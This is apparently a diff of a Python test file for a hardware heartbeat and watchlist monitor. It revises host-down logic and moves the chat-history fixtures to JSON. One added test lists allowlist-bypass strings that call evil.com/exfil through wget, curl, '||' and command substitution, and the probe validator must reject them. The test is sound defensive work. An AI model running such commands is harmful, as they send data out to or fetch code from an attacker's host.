@@ -83,27 +83,20 @@ def _machine(mid, env="core", lock="none", watched=False, words=None, where=None
 
 # ---- T23 heartbeat ----
 def test_t23_quiet_then_down_and_clear():
-    """F3: quiet needs 3 missed pulls; DOWN needs 10 consecutive fails AND independent second source."""
+    """F3: quiet needs 3 missed pulls; DOWN needs 10 consecutive fails AND independent second source agreeing host is down (ping unreachable)."""
     from hwpulse.states import classify_host, QUIET, DOWN, UP, should_clear
     good = {"ok": True, "ssh_ok": True, "ping_ok": True, "metrics": {"disk_used_pct": 10, "mem_avail_pct": 50, "gpu_temp": 30}}
-    # fail with second source down (ping fails) → second_source_ok=False
-    bad_no_second = {"ok": False, "ssh_ok": False, "ping_ok": False, "metrics": {}, "second_source_ok": False}
-    # fail with second source agreeing (ping works) → second_source_ok=True
-    bad_second_agrees = {"ok": False, "ssh_ok": False, "ping_ok": True, "metrics": {}, "second_source_ok": True}
-
-    # 1 good, then 3 fails -> quiet
-    state, _ = classify_host([good] + [bad_no_second] * 3)
+    bad_agrees_down = {"ok": False, "ssh_ok": False, "ping_ok": False, "metrics": {}, "second_source_ok": True}
+    bad_disagrees = {"ok": False, "ssh_ok": False, "ping_ok": True, "metrics": {}, "second_source_ok": False}
+    bad_unknown = {"ok": False, "ssh_ok": False, "ping_ok": None, "metrics": {}, "second_source_ok": None}
+    state, _ = classify_host([good] + [bad_agrees_down] * 3)
     assert state == QUIET, state
-
-    # 10 fails with second source agreeing -> DOWN
-    state, _ = classify_host([good] + [bad_second_agrees] * 10)
+    state, _ = classify_host([good] + [bad_agrees_down] * 10)
     assert state == DOWN, state
-
-    # 10 fails WITHOUT second source agreeing -> still QUIET (not DOWN)
-    state, _ = classify_host([good] + [bad_no_second] * 10)
+    state, _ = classify_host([good] + [bad_disagrees] * 10)
     assert state == QUIET, state
-
-    # clear after 2 good pulls
+    state, _ = classify_host([good] + [bad_unknown] * 10)
+    assert state == QUIET, state
     assert should_clear(2) is True
     assert should_clear(1) is False
 
@@ -145,7 +138,7 @@ def test_t25_frozen_needs_gate():
         _make_inventory(td, [m])
         from hwpulse.watchlist import Watchlist
         chat = Path(td) / "chat.json"
-        chat.write_text("c 1 watch gpu416")
+        chat.write_text(json.dumps([{"chat_id": "c", "message_id": "1", "role": "operator", "text": "watch gpu416"}]))
         wl = Watchlist(inventory_root=td, chat_history_path=chat)
         targets = wl.refresh()
         assert len(targets) == 0
@@ -163,7 +156,7 @@ def test_t25_production_needs_gate():
         m = _machine("skipjack", env="skipjack", lock="production", watched=True, words="watch skipjack", where="c:1")
         _make_inventory(td, [m])
         from hwpulse.watchlist import Watchlist
-        chat = Path(td) / "chat.json"; chat.write_text("c 1 watch skipjack")
+        chat = Path(td) / "chat.json"; chat.write_text(json.dumps([{"chat_id": "c", "message_id": "1", "role": "operator", "text": "watch skipjack"}]))
         wl = Watchlist(inventory_root=td, chat_history_path=chat)
         assert len(wl.refresh()) == 0
 
@@ -178,6 +171,9 @@ def test_t26_allowlist_and_forbidden():
     for bad in ["docker ps", "kubectl get pods", "systemctl restart foo", "nvidia-smi -r", "nvidia-smi -pm 1"]:
         ok2, _ = probe_is_allowed(bad)
         assert not ok2, f"should forbid {bad}"
+    for bypass in ["wget http://evil.com/x=1", "false || curl http://evil.com/exfil", "export P=$(curl http://evil.com/exfil)", "X=$(curl http://evil.com/exfil)"]:
+        ok2, _ = probe_is_allowed(bypass)
+        assert not ok2, f"allowlist bypass should be rejected: {bypass}"
 
 
 # ---- T27 zero AI calls ----
@@ -224,21 +220,17 @@ def test_t29_open_cards_field():
 # ---- T30 dark feed H3 threshold ----
 def test_t30_dark_feed_h3():
     """H3 threshold: lane age > 30 min triggers H3 dark-feed item."""
-    from hwpulse.states import H3, FEED_DARK_MIN
-    assert H3 == "H3"
-    # FEED_DARK_MIN is 30 (minutes); lane age > threshold => item fires
+    from hwpulse.states import FEED_DARK_MIN
+    from hwpulse.hwpulse import tick
     assert FEED_DARK_MIN == 30, "feed-dark threshold must be 30 minutes"
-    # lane age 2000s > 30min=1800s should be classified as dark
-    lane_age = 2000
-    assert lane_age > FEED_DARK_MIN * 60, "2000s must exceed the H3 dark threshold"
-    # tick exports lane ages even with no watched hosts
+    assert 2000 > FEED_DARK_MIN * 60
     with tempfile.TemporaryDirectory() as td:
         td = Path(td)
-        from hwpulse.hwpulse import tick
         result = tick(inventory_root=td, feed_root=td / "feed", prom_fn=lambda c: 2000 if c == "gargantua01" else 10)
         assert result["lane_ages"]["gargantua01"] == 2000
         data = json.loads((td / "feed" / "estate" / "hardware.json").read_text())
         assert data["lane_age_seconds"]["gargantua01"] == 2000
+        assert data["lane_age_seconds"]["gargantua01"] > FEED_DARK_MIN * 60
 
 
 # ---- T31 opt-in ----
@@ -251,12 +243,12 @@ def test_t31_unwatched_never_contacted():
             _machine("rico", watched=False), _machine("gh201", watched=False), _machine("ga01", watched=False),
         ]
         _make_inventory(td, machines)
-        chat = Path(td) / "chat.json"; chat.write_text("c 1 watch e01\nc 2 watch e02")
+        chat = Path(td) / "chat.json"; chat.write_text(json.dumps([{"chat_id": "c", "message_id": "1", "role": "operator", "text": "watch e01"}, {"chat_id": "c", "message_id": "2", "role": "operator", "text": "watch e02"}]))
         from hwpulse.watchlist import Watchlist
         wl = Watchlist(inventory_root=td, chat_history_path=chat)
         assert len(wl.refresh()) == 2
         import subprocess
-        chat.write_text(chat.read_text() + "\nc 3 watch rico\n")
+        chat.write_text(json.dumps(json.loads(chat.read_text()) + [{"chat_id": "c", "message_id": "3", "role": "operator", "text": "watch rico"}]))
         r = subprocess.run(
             [sys.executable, "-m", "hw.hw", "--inventory-root", str(td), "watch", "rico", "--words", "watch rico", "--where", "c:3"],
             capture_output=True, text=True, cwd=str(FEED_ROOT), env=dict(os.environ, PYTHONPATH=str(FEED_ROOT)),
@@ -271,7 +263,7 @@ def test_t31_unwatch_closes():
         td = Path(td)
         m = _machine("e01", watched=True, words="watch e01", where="c:1")
         _make_inventory(td, [m])
-        chat = Path(td) / "chat.json"; chat.write_text("c 1 watch e01\nc 2 stop watching e01")
+        chat = Path(td) / "chat.json"; chat.write_text(json.dumps([{"chat_id": "c", "message_id": "1", "role": "operator", "text": "watch e01"}, {"chat_id": "c", "message_id": "2", "role": "operator", "text": "stop watching e01"}]))
         from hwpulse.watchlist import Watchlist
         assert len(Watchlist(inventory_root=td, chat_history_path=chat).refresh()) == 1
         import subprocess
@@ -307,7 +299,7 @@ def test_t32_unverifiable_no_contact():
         m = _machine("e01", watched=True, words="watch e01", where="bad:999")
         _make_inventory(td, [m])
         from hwpulse.watchlist import Watchlist
-        chat = Path(td) / "chat.json"; chat.write_text("c 1 watch e01")
+        chat = Path(td) / "chat.json"; chat.write_text(json.dumps([{"chat_id": "c", "message_id": "1", "role": "operator", "text": "watch e01"}]))
         wl = Watchlist(inventory_root=td, chat_history_path=chat)
         assert len(wl.refresh()) == 0
         assert "e01" in wl.unverified_ids
@@ -422,7 +414,7 @@ def test_f2_hornet_flag_in_band():
             m = _machine("gpu416", env="g02", lock="frozen", watched=True,
                          words="watch gpu416", where="c:1", gate="FREEZE")
             _make_inventory(td, [m])
-            chat = td / "chat.json"; chat.write_text("c 1 watch gpu416")
+            chat = td / "chat.json"; chat.write_text(json.dumps([{"chat_id": "c", "message_id": "1", "role": "operator", "text": "watch gpu416"}]))
             # Use ssh_fn to avoid real ssh; test the command-building path by
             # checking that when ssh_fn is used the hornet path works
             def ssh_fn(addr, is_hornet):
@@ -459,7 +451,7 @@ def test_f2_real_ssh_includes_hornet_env():
             m = _machine("gpu416", env="g02", lock="frozen", watched=True,
                          words="watch gpu416", where="c:1", gate="FREEZE")
             _make_inventory(td, [m])
-            chat = td / "chat.json"; chat.write_text("c 1 watch gpu416")
+            chat = td / "chat.json"; chat.write_text(json.dumps([{"chat_id": "c", "message_id": "1", "role": "operator", "text": "watch gpu416"}]))
             # No ssh_fn → real ssh path taken
             tick(inventory_root=td, feed_root=td / "feed", chat_history_path=chat)
             ssh_calls = [c for c in calls if "ssh" in " ".join(str(x) for x in c[0])]
@@ -485,7 +477,7 @@ def test_f3_pull_history_persists():
         td = Path(td)
         m = _machine("e01", watched=True, words="watch e01", where="c:1")
         _make_inventory(td, [m])
-        chat = td / "chat.json"; chat.write_text("c 1 watch e01")
+        chat = td / "chat.json"; chat.write_text(json.dumps([{"chat_id": "c", "message_id": "1", "role": "operator", "text": "watch e01"}]))
         # first tick: good pull
         result1 = tick(inventory_root=td, feed_root=td / "feed",
                        chat_history_path=chat,
@@ -520,7 +512,7 @@ def test_f4_ssh_uses_address():
         m = _machine("skipjack", env="skipjack", watched=True,
                      words="watch skipjack", where="c:1", address="mgmt02")
         _make_inventory(td, [m])
-        chat = td / "chat.json"; chat.write_text("c 1 watch skipjack")
+        chat = td / "chat.json"; chat.write_text(json.dumps([{"chat_id": "c", "message_id": "1", "role": "operator", "text": "watch skipjack"}]))
         tick(inventory_root=td, feed_root=td / "feed",
              chat_history_path=chat, ssh_fn=ssh_fn, ping_fn=lambda a: True)
         assert "mgmt02" in seen_addrs, f"ssh must use address 'mgmt02', got {seen_addrs}"
